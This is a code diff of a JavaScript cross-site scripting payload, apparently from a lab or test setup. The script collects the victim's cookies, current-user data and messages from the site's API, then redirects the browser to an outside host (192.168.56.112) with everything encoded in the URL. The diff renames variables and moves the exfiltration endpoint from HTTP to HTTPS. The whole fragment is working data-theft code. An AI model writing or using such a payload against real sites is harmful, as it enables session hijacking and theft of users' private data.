@@ -6,21 +6,23 @@
     data += "COOKIE=" + document.cookie + "\n";
 
     try {
-      const user = await fetch("/api/current_user");
-      data += "CURRENT_USER=" + await user.text() + "\n";
-    } catch (e) {
-      data += "CURRENT_USER_ERROR=" + e + "\n";
+      const userResponse = await fetch("/api/current_user");
+      data += "CURRENT_USER=" + await userResponse.text() + "\n";
+    } catch (error) {
+      data += "CURRENT_USER_ERROR=" + error + "\n";
     }
 
     try {
-      const msg = await fetch("/api/messages");
-      data += "MESSAGES=" + await msg.text() + "\n";
-    } catch (e) {
-      data += "MESSAGES_ERROR=" + e + "\n";
+      const messagesResponse = await fetch("/api/messages");
+      data += "MESSAGES=" + await messagesResponse.text() + "\n";
+    } catch (error) {
+      data += "MESSAGES_ERROR=" + error + "\n";
     }
-  } catch (e) {
-    data += "GENERAL_ERROR=" + e;
+  } catch (error) {
+    data += "GENERAL_ERROR=" + error + "\n";
   }
 
-  location.href = "http://192.168.56.112:8000/leak?d=" + encodeURIComponent(data);
+  location.href =
+    "https://192.168.56.112:8443/leak?d=" +
+    encodeURIComponent(data);
 })();
